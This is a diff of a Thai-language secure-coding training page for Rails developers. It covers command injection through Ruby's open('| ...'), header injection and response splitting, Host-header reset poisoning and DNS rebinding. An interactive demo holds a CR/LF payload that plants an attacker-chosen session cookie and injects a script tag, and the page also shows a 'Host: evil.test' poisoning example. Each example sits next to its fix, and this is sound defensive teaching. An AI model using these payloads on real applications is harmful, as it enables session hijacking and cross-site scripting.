-<p><code>open("| ls")</code> รัน <code>ls</code> การ "เปิดไฟล์" ด้วยชื่อจากผู้ใช้จึงรันคำสั่งได้ Ruby 3.3 ประกาศเลิกใช้พฤติกรรมนี้แล้ว แต่ยังมีแอปจำนวนมากที่ใช้ Ruby รุ่นเก่า ให้ใช้ <code>File.open</code></p>
+<div class="rp no"><code>system("convert", "--", name)</code> ปลอดภัย แต่ <code>system("convert #{name}")</code>, backtick, <code>%x()</code> และ <code>Kernel#open("| ...")</code> ไม่ปลอดภัย</div>
 <h2 class="h-danger" id="header">4.7 Header injection</h2>
-<p>header คือบรรทัดข้อความ ถ้า input ที่มีการขึ้นบรรทัดใหม่ไปอยู่ในนั้น ผู้โจมตีก็เพิ่ม header ของตัวเองได้ หรือแม้แต่ทั้งหน้าปลอม</p>
+<p>การขึ้นบรรทัดใหม่ (<code>\r\n</code>) ใน header ทำให้แทรก header หรือแบ่ง response ได้ ส่วน <code>Host</code> header ที่ไม่ตรวจทำให้เกิด password-reset poisoning และ DNS rebinding</p>
 <div class="demo"><header><b>sim: HTTP response ดิบ</b><span>input ของผู้ใช้ไปอยู่ใน header Location</span></header><div class="body">
 <label for="hd-in">GET /go?to= (ค่าที่ URL-decode แล้ว แสดง \r\n ให้เห็น)</label><input id="hd-in" type="text" value="/home\r\nSet-Cookie: sid=attacker-chosen\r\n\r\n&lt;script&gt;alert(1)&lt;/script&gt;"/>
 <div class="row" style="margin-top:8px"><button class="btn" data-hd="/home" type="button">normal</button><button class="btn" data-hd="/home\r\nSet-Cookie: sid=attacker-chosen" type="button">inject cookie</button><button class="btn" data-hd="/home\r\nSet-Cookie: sid=attacker-chosen\r\n\r\n&lt;script&gt;alert(1)&lt;/script&gt;" type="button">response splitting</button><label><input id="hd-fix" type="checkbox"/> ปฏิเสธ CR/LF (เฟรมเวิร์กสมัยใหม่ทำแบบนี้)</label></div>
 <div class="out" id="hd-out" style="margin-top:10px"></div>
 </div></div>
-<p>เฟรมเวิร์กสมัยใหม่ปฏิเสธการขึ้นบรรทัดใหม่ใน header โค้ดที่สร้าง header เองก็ควรทำเช่นกัน</p>
-
-<div class="rp yes">Rails และ app server สมัยใหม่อย่าง Puma ปฏิเสธการขึ้นบรรทัดใหม่ในค่า header ให้แล้ว</div>
-<h3>DNS rebinding และการโจมตีผ่าน Host header</h3>
-<p>แอปมักสร้างลิงก์ในอีเมลจาก header <code>Host</code> ซึ่ง client เป็นคนกำหนด ส่ง <code>Host: evil.test</code> มากับคำขอรีเซ็ต เหยื่อจะได้อีเมลจริงที่ลิงก์ไป evil.test</p>
-
-<p><b>DNS rebinding</b> เป็นเทคนิคที่ใกล้เคียงกัน โดเมนของผู้โจมตีชี้ไปที่เซิร์ฟเวอร์ของเขาก่อน แล้วสลับไปชี้ที่ที่อยู่ภายในอย่าง <code>127.0.0.1</code> เบราว์เซอร์ของเหยื่อจึงไปคุยกับบริการบนเครื่องหรือในเครือข่ายของเหยื่อเอง แต่คำขอเหล่านั้นยังมี hostname ของผู้โจมตีอยู่ใน <code>Host</code></p>
-<p>ทางแก้ทั้งสองแบบ: กำหนด allowlist ของ hostname (ปฏิเสธค่า <code>Host</code> ที่ไม่รู้จัก) และสร้างลิงก์ในอีเมลจาก config</p>
+<div class="rp yes">Rails และ Puma ปฏิเสธการขึ้นบรรทัดใหม่ CR/LF ในค่า header ให้แล้ว</div>
 <div class="code">
-<pre data-lang="rails"><span class="c"># config/environments/production.rb: HostAuthorization (dev-only by default)</span>
+<pre data-lang="rails"><span class="c"># config/environments/production.rb: allowlist Host header (dev-only by default)</span>
 config.hosts = ["app.example.com", "www.example.com"]
 config.host_authorization = { exclude: -&gt;(req) { req.path == "/up" } }   <span class="c"># health check</span>
 
@@ -351,7 +307,7 @@ app.use((req, res, next) =&gt; ALLOWED.has(req.hostname) ? next() : res.sendStat
 <span class="ok">// build links from config, never from req.headers.host</span>
 const resetUrl = new URL(`/reset?token=${token}`, process.env.APP_BASE_URL);</pre>
 </div>
-<div class="rp partial"><code>config.hosts</code> เปิดแค่ใน development ให้ตั้งใน <code>production.rb</code> พร้อม <code>action_mailer.default_url_options</code></div>
+<div class="rp partial"><code>config.hosts</code> เปิดแค่ใน development—ให้ตั้งใน <code>production.rb</code> พร้อม <code>action_mailer.default_url_options</code></div>
 
 <h2 class="h-try" id="check">ลองเช็กความเข้าใจ</h2>
 <div class="quiz" data-a="2"><p>หน้าโปรไฟล์ใช้ <code>&lt;%= link_to "Website", @user.website %&gt;</code> ทั้งที่เปิด ERB auto-escape ไว้แล้ว ทำไมยังเกิด XSS ได้?</p><div class="opts"><button type="button">เพราะ <code>link_to</code> ปิดการ escape ทั้งหมด</button><button type="button">เพราะเครื่องหมายคำพูดใน URL ไม่ถูกแปลง</button><button type="button">เพราะ URL แบบ <code>javascript:fetch(...)</code> ไม่ได้ใช้แท็ก HTML เลย การ escape จึงไม่ช่วย และโค้ดจะรันทันทีที่มีคนคลิก</button><button type="button">เพราะ ERB กันเฉพาะแท็ก <code>&lt;script&gt;</code></button></div><p class="explain">การแปลงอักขระ HTML ไม่ได้บล็อก scheme อันตราย ต้องตรวจให้ URL ขึ้นต้นด้วย <code>\Ahttps?://</code> ก่อนนำไปสร้างลิงก์เสมอ</p></div>
@@ -362,7 +318,7 @@ const resetUrl = new URL(`/reset?token=${token}`, process.env.APP_BASE_URL);</pr
   </main>
   <footer class="site">อ้างอิงจาก <a href="https://guides.rubyonrails.org/security.html">Ruby on Rails Security Guide</a> (CC BY-SA 4.0), <a href="https://cheatsheetseries.owasp.org/">OWASP Cheat Sheet Series</a>, <a href="https://owasp.org/Top10/2025/">OWASP Top 10:2025</a> และ <a href="https://infosec.mozilla.org/guidelines/web_security.html">Mozilla Web Security Guidelines</a> เขียนสำหรับทีมพัฒนาของเรา ตัวอย่างโค้ดเพื่อการอธิบาย ข้อความในผลการจำลองบางส่วนยังเป็นภาษาอังกฤษ</footer>
 </div>
-<script src="../assets/site.js?v=3679aafbd8"></script>
+<script src="../assets/site.js?v=c2576142b5"></script>
 <script src="../assets/pages/04-xss-and-other-injection.js?v=4ff1234583"></script>
 </body>
 </html>
